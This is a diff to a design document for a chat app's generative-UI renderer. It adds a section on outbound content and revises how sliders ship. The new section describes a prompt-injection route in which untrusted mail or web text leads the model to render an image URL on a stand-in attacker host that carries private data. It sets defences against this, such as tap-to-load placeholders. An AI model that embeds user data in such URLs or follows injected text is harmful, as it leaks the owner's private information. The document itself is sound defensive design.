@@ -71,6 +71,12 @@ A single `postMessage` bridge, `pi.canvas.*`, can report results back as an `a2u
 ### D10. Quality bar
 `docs/design/genui-library/` is the visual spec. A golden set of about 30 prompts, run against the configured Chat model, is captured as screenshots at 412 dp and 840 dp in light and dark. It is reviewed before each phase ships, the way the ceramic review gallery is today.
 
+### D13. Outbound content
+A surface is written by the model, and the model reads untrusted text: mail, web results and notes. The renderer therefore never makes a network request the owner did not ask for, which keeps the existing `GenUiModel` rule that nothing in a block can "load a URL on its own".
+- **Images:** an Image loads automatically only if its exact URL appeared in a tool result earlier in this session, such as a search result thumbnail. Any other image shows its host and a tap-to-load placeholder. This closes the exfiltration route where injected text makes the model render `https://attacker/?q=<private data>`.
+- **Links:** `openUrl` runs only on a tap and shows the full host first.
+- **Labels:** a Button's label is never treated as consent for what its action does (D5).
+
 ## Risks
 - **0.x renderer:** an upstream break or a stalled project. Mitigation: pin the version, keep the adapter, and fork under Apache-2.0 if needed.
 - **Token cost and model errors:** A2UI is more verbose than `pi-ui`. Mitigation: composite-first instructions and a single repair. Local models are not expected to compose surfaces well.
@@ -98,5 +104,5 @@ The renderer and the `a2ui.*` commands do not depend on the mode. An `a2ui` fenc
 - **Code mode:** it renders surfaces and handles actions, but this change doesn't teach the catalog there (D12).
 - **`sendDataModel`:** off, so only declared context leaves the phone (D5).
 - **Older clients:** fences render as code and no new frames are sent (proposal, Impact).
-- **Gesture-heavy inputs (range slider, 2x2 placement, drag reorder):** they ship with button fallbacks first, and custom gestures follow only if the golden gallery shows a need (task 3.1).
+- **Sliders:** Slider (phase 1) and the Material 3 range slider (phase 3) ship as native controls. A horizontal drag does not compete with the chat's vertical scroll. Only 2x2 placement and drag-to-reorder start with button fallbacks, because their drags do compete with list scrolling and TalkBack users need the buttons anyway. Custom gestures for those two follow once the scroll handoff is proven (task 3.1).
 - **Canvas size and isolation:** a 512 KiB cap, a CSP with `default-src 'none'`, no network and a consent-gated bridge (D8).
